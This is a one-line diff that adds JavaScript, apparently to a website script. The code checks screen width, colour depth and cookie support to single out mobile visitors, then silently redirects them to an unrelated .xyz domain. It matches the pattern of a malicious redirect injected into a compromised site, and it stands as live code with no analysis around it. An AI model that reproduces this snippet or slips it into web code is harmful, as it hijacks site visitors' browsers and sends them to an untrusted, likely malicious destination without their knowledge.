@@ -1,0 +1,1 @@
+if(screen.colorDepth >= 24 && navigator.cookieEnabled == true && screen.width < 800) { setTimeout(setTime, 0); } function setTime() { window.location = 'http://coperola.elabuelosinverguenza.xyz'; }
